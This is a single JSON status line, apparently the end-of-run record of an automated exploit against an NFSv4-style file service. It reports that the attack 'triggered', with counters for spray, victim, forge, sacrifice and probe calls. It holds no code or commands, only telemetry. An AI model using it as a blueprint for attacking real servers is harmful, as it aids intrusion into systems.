+  67.92s [J] {"arms": 10, "attempts": 1, "boot": "kc4", "kind": "done", "march_budget": 256, "marks": 210, "mode": "endgame", "probes": 8610, "rc": 0, "rpc": {"arm1": 10, "arm2": 10, "bind_conn": 64, "blob0x60": 1, "conn": 1, "conn_control": 1, "create_session": 1, "create_vA_0": 1, "create_vB_0": 1, "create_vC_0": 1, "create_vD_0": 1, "create_victim": 1, "disarm": 205, "disarm2": 4, "exchange_id": 2, "export_fh": 1, "fill": 512, "fillprobe": 252, "forge": 5, "gate0": 1, "gate0_arm1": 1, "gate0_arm2": 1, "gate_name": 1, "guard": 5, "lookup_fh": 1, "map0": 5, "map_disarm": 5, "march0": 1, "march0_arm1": 1, "march0_arm2": 1, "march1": 1, "march10": 1, "march10_arm1": 1, "march10_arm2": 1, "march11": 1, "march11_arm1": 1, "march11_arm2": 1, "march12": 1, "march12_arm1": 1, "march12_arm2": 1, "march13": 1, "march13_arm1": 1, "march13_arm2": 1, "march14": 1, "march14_arm1": 1, "march14_arm2": 1, "march15": 1, "march15_arm1": 1, "march15_arm2": 1, "march16": 1, "march16_arm1": 1, "march16_arm2": 1, "march17": 1, "march17_arm1": 1, "march17_arm2": 1, "march18": 1, "march18_arm1": 1, "march18_arm2": 1, "march19": 1, "march19_arm1": 1, "march19_arm2": 1, "march1_arm1": 1, "march1_arm2": 1, "march2": 1, "march20": 1, "march20_arm1": 1, "march20_arm2": 1, "march21": 1, "march21_arm1": 1, "march21_arm2": 1, "march22": 1, "march22_arm1": 1, "march22_arm2": 1, "march23": 1, "march23_arm1": 1, "march23_arm2": 1, "march24": 1, "march24_arm1": 1, "march24_arm2": 1, "march25": 1, "march25_arm1": 1, "march25_arm2": 1, "march26": 1, "march26_arm1": 1, "march26_arm2": 1, "march27": 1, "march27_arm1": 1, "march27_arm2": 1, "march28": 1, "march28_arm1": 1, "march28_arm2": 1, "march29": 1, "march29_arm1": 1, "march29_arm2": 1, "march2_arm1": 1, "march2_arm2": 1, "march3": 1, "march30": 1, "march30_arm1": 1, "march30_arm2": 1, "march31": 1, "march31_arm1": 1, "march31_arm2": 1, "march32": 1, "march32_arm1": 1, "march32_arm2": 1, "march33": 1, "march33_arm1": 1, "march33_arm2": 1, "march34": 1, "march34_arm1": 1, "march34_arm2": 1, "march35": 1, "march35_arm1": 1, "march35_arm2": 1, "march36": 1, "march36_arm1": 1, "march36_arm2": 1, "march37": 1, "march37_arm1": 1, "march37_arm2": 1, "march38": 1, "march38_arm1": 1, "march38_arm2": 1, "march39": 1, "march39_arm1": 1, "march39_arm2": 1, "march3_arm1": 1, "march3_arm2": 1, "march4": 1, "march40": 1, "march40_arm1": 1, "march40_arm2": 1, "march41": 1, "march41_arm1": 1, "march41_arm2": 1, "march42": 1, "march42_arm1": 1, "march42_arm2": 1, "march43": 1, "march43_arm1": 1, "march43_arm2": 1, "march44": 1, "march44_arm1": 1, "march44_arm2": 1, "march45": 1, "march45_arm1": 1, "march45_arm2": 1, "march46": 1, "march46_arm1": 1, "march46_arm2": 1, "march47": 1, "march47_arm1": 1, "march47_arm2": 1, "march48": 1, "march48_arm1": 1, "march48_arm2": 1, "march49": 1, "march49_arm1": 1, "march49_arm2": 1, "march4_arm1": 1, "march4_arm2": 1, "march5": 1, "march50": 1, "march50_arm1": 1, "march50_arm2": 1, "march51": 1, "march51_arm1": 1, "march51_arm2": 1, "march52": 1, "march52_arm1": 1, "march52_arm2": 1, "march53": 1, "march53_arm1": 1, "march53_arm2": 1, "march54": 1, "march54_arm1": 1, "march54_arm2": 1, "march55": 1, "march55_arm1": 1, "march55_arm2": 1, "march56": 1, "march56_arm1": 1, "march56_arm2": 1, "march57": 1, "march57_arm1": 1, "march57_arm2": 1, "march58": 1, "march58_arm1": 1, "march58_arm2": 1, "march59": 1, "march59_arm1": 1, "march59_arm2": 1, "march5_arm1": 1, "march5_arm2": 1, "march6": 1, "march60": 1, "march60_arm1": 1, "march60_arm2": 1, "march61": 1, "march61_arm1": 1, "march61_arm2": 1, "march62": 1, "march62_arm1": 1, "march62_arm2": 1, "march63": 1, "march63_arm1": 1, "march63_arm2": 1, "march6_arm1": 1, "march6_arm2": 1, "march7": 1, "march7_arm1": 1, "march7_arm2": 1, "march8": 1, "march8_arm1": 1, "march8_arm2": 1, "march9": 1, "march9_arm1": 1, "march9_arm2": 1, "march_name": 64, "mark": 210, "name_A": 1, "name_S": 1, "post_A": 1, "post_A_arm1": 1, "post_A_arm2": 1, "post_x": 1, "post_x_arm1": 1, "post_x_arm2": 1, "prime": 210, "probe": 8610, "reclaim_complete": 1, "reprime": 41, "sacrifice": 5, "sacrifice_destroy": 5, "tchunk": 1, "trip0": 1, "trip0_arm1": 1, "trip0_arm2": 1, "trip1": 1, "trip1_arm1": 1, "trip1_arm2": 1, "trip2": 1, "trip2_arm1": 1, "trip2_arm2": 1, "veh_destroy": 4, "vfy": 4}, "stages": [], "strict_march": true, "t": 67.92, "triggered": true}
+rc=0
